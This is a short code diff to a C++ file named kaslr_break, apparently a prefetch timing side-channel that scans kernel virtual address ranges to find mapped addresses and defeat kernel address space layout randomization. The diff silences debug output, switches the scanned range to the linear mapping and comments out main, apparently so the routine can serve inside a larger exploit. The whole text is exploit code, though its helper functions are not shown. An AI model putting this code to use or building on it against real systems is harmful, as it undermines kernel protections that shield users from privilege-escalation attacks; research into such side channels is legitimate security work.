@@ -1,5 +1,4 @@
 #include "kaslr_break.hpp"
-#include <stdio.h>
 #include <sys/mman.h>
 #include <vector>
 #include <algorithm>
@@ -34,7 +33,7 @@ static uint64_t address_is_mapped(uint8_t *addr)
     }
     
     uint64_t median = median_sort(times, NR_TESTS);
-    printf("[+]addr 0x%lx %lu\n", addr, median);
+    // printf("[+]addr 0x%lx %lu\n", addr, median);
 
     return median;
 }
@@ -47,12 +46,7 @@ kva_t kaslr_break(){
     std::vector<kva_t> addrs;
 
     prefetch_warmup();   
-    // for(p = KVA_START; p < KVA_END; p += LINEAR_MAPPING_ALIGN) {
-    //     timings.push_back(address_is_mapped((uint8_t *) p));
-    //     addrs.push_back(p);
-    // }
-
-    for(p = KERNEL_START; p < KERNEL_END; p += LINEAR_KERNEL_ALIGN) {
+    for(p = KVA_START; p < KVA_END; p += LINEAR_MAPPING_ALIGN) {
         timings.push_back(address_is_mapped((uint8_t *) p));
         addrs.push_back(p);
     }
@@ -83,8 +77,8 @@ kva_t kaslr_break(){
 }
 
 
-int main(void)
-{
-    kaslr_break();
-    return 0;
-}
+// int main(void)
+// {
+//     kaslr_break();
+//     return 0;
+// }
